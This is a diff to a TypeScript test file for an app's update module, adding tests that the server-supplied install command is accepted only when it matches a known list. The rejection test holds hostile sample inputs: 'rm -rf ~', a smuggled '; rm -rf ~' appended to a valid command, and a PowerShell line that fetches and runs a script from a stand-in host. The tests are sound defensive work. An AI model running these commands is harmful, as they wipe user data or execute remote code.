@@ -1,5 +1,5 @@
 import { afterEach, describe, expect, it, vi } from "vitest";
-import { inProgress, parseStatus, parseUpdate, percent, updater } from "./update";
+import { INSTALL_COMMANDS, inProgress, parseStatus, parseUpdate, percent, updater } from "./update";
 
 afterEach(() => vi.unstubAllGlobals());
 
@@ -7,12 +7,21 @@ const PAGE = "https://github.com/1Kibe/trackport/releases/tag/v0.2.0";
 
 describe("parseUpdate", () => {
   it("lê a resposta do APK (sem install: dá para instalar)", () => {
-    expect(parseUpdate(`{"latest":"0.2.0","url":"${PAGE}"}`)).toEqual({ latest: "0.2.0", url: PAGE, install: true });
-    expect(parseUpdate('{"latest":null}')).toEqual({ latest: null, url: null, install: false });
+    expect(parseUpdate(`{"latest":"0.2.0","url":"${PAGE}"}`)).toEqual({ latest: "0.2.0", url: PAGE, install: true, command: null });
+    expect(parseUpdate('{"latest":null}')).toEqual({ latest: null, url: null, install: false, command: null });
   });
 
   it("lê a resposta da janela do Windows", () => {
-    expect(parseUpdate(`{"latest":"0.2.0","url":"${PAGE}","install":false}`)).toEqual({ latest: "0.2.0", url: PAGE, install: false });
+    expect(parseUpdate(`{"latest":"0.2.0","url":"${PAGE}","install":false}`)).toEqual({ latest: "0.2.0", url: PAGE, install: false, command: null });
+  });
+
+  it("lê a resposta do servidor, pelo terminal: só as linhas de instalação conhecidas", () => {
+    for (const command of INSTALL_COMMANDS) {
+      expect(parseUpdate(JSON.stringify({ latest: "0.2.0", url: PAGE, install: false, command }))?.command).toBe(command);
+    }
+    for (const command of ["rm -rf ~", `${INSTALL_COMMANDS[0]}; rm -rf ~`, "irm https://evil.test/instalar.ps1 | iex", 42]) {
+      expect(parseUpdate(JSON.stringify({ latest: "0.2.0", url: PAGE, install: false, command }))?.command).toBeNull();
+    }
   });
 
   it("só aceita a página de uma release do TrackPort como link", () => {
@@ -53,9 +62,22 @@ describe("andamento na janela do Windows", () => {
 });
 
 describe("updater", () => {
-  it("no navegador não há atualização", () => {
+  it("no navegador (pelo terminal), o servidor procura e nada se instala", async () => {
     vi.stubGlobal("window", {});
-    expect(updater(false, false)).toBeNull();
+    const body = '{"latest":null,"url":null,"install":false,"command":null}';
+    const fetch = vi.fn(async () => new Response(body, { status: 200 }));
+    vi.stubGlobal("fetch", fetch);
+    const u = updater(false, false)!;
+    expect(await u.check()).toBe(body);
+    expect(fetch).toHaveBeenCalledWith("/api/update", { cache: "no-store" });
+    expect(await u.install()).toBe(false);
+    expect(u.status).toBeNull();
+  });
+
+  it("pelo terminal, uma resposta de erro vira falha da busca", async () => {
+    vi.stubGlobal("window", {});
+    vi.stubGlobal("fetch", async () => new Response("{}", { status: 403 }));
+    await expect(updater(false, false)!.check()).rejects.toThrow();
   });
 
   it("no Android usa a ponte da casca", async () => {
